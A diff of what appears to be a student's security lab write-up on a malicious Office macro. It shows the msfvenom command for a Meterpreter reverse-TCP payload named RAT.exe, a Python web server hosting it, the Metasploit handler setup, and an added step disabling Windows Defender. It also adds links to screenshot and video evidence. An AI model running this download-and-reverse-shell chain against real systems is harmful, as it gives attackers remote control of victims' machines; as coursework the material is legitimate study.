@@ -182,7 +182,8 @@ End Sub
 ```
 
 4. Replace the placeholder IP address (**YOUR\_ACTUAL\_IP**) with the IP address of your attack VM: `10.0.17.25`  
-5. Set up your Metasploit listener to receive the connection  
+5. Set up your Metasploit listener to receive the connection
+#### Ensure Real-Time Protection is off in Windows Defender 
 #### Two ports, two jobs:
 * Port 80 = the download port. The macro hardcodes http://10.0.17.25:80/RAT.exe, so my web server must listen on 80 and serve a file literally named `RAT.exe`.
 * LPORT (e.g. 5555) = the callback port. This is where the running payload connects back to your handler. It has nothing to do with port 80. Your 5555 is fine here.
@@ -191,12 +192,12 @@ End Sub
 msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.0.17.25 LPORT=5555 -f exe -o RAT.exe
 ```
 
-#### Host it on port 80 from the directory containing `RAT.exe`
+#### Host it on port 80 from the directory containing `RAT.exe`:
 ```
 python3 -m http.server 80
 ```
 
-#### Start the handler in a new terminal
+#### Start the handler in a new terminal:
 ```
 msfconsole -q
 use exploit/multi/handler
@@ -205,6 +206,13 @@ set LHOST 10.0.17.25
 set LPORT 5555
 exploit
 ```
+
+* Output Screenshot:
+<img width="714" height="288" alt="image" src="https://github.com/user-attachments/assets/1d3816a3-16c6-4667-99fc-567d87823e9b" />
+
+* Output Screenshot:
+<img width="697" height="429" alt="image" src="https://github.com/user-attachments/assets/525de473-bac6-415a-abbd-6f2f107e9ae7" />
+
 
 6. Click the **Play button** in the VBA editor to execute the macro  
 7. Verify that a shell session is established in Metasploit  
@@ -219,8 +227,10 @@ exploit
 | Submit the following:  
 1. a video showing the VBA editor with your macro code being pasted.
 * Video: [Video 1](https://www.icloud.com/photos/#/icloudlinks/026K1VFiE2McJ9SLJCvs5KYEQ/)  
-2. a video of the macro executing and the download occurring,  
-3. a video of the Meterpreter session being established in Metasploit,  
+2. a video of the macro executing and the download occurring.
+* Video: [Video 2](https://www.icloud.com/photos/#/icloudlinks/0dfDJ9vVqSRahMMP4VCmlylMg/)  
+3. a video of the Meterpreter session being established in Metasploit
+* Video: [Video 3](https://share.icloud.com/photos/030OBcqtj_dx5IQrFOwAtCdEg)  
 4. an explanation of how this macro achieves code execution, and  
 5. the MITRE ATT\&CK technique ID.  
 
